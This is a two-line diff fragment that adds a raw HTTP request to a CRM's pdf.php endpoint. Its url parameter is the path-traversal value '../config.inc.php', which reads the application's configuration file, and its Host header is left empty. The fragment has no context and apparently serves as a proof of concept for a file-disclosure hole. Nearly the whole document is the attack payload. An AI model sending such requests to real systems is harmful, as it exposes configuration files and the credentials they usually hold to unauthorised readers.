@@ -1,0 +1,2 @@
+GET /crm/data/pdf.php?url=../config.inc.php HTTP/1.1
+Host:
